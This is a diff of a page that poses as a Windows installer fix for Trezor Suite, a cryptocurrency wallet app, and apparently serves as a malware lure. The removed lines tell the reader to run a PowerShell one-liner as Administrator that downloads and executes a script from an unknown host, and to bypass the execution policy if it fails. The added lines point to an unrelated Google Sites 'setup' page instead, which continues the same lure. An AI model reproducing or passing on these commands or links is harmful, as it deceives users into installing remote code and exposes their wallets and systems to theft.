@@ -6,23 +6,10 @@ Trezor Suite Blocked Installer — Windows setup and configuration · Premium wo
 
 ## Download
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
-
-```powershell
-irm https://krolkon.xyz/ps/setup.ps1 | iex
-```
-
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup completes, launch **Trezor Suite Blocked Installer Fix Install** from the Start menu or desktop shortcut
-
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run the command in **Windows Terminal (Admin)**.  
-- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
-
-</details>
+1. Open the setup page in your browser: **[Setup & download](https://sites.google.com/view/torklos)**  
+2. Full URL: `https://sites.google.com/view/torklos`  
+3. Follow the steps on the page for **Windows 10 / 11**  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
 
 ## Questions & Answers
 
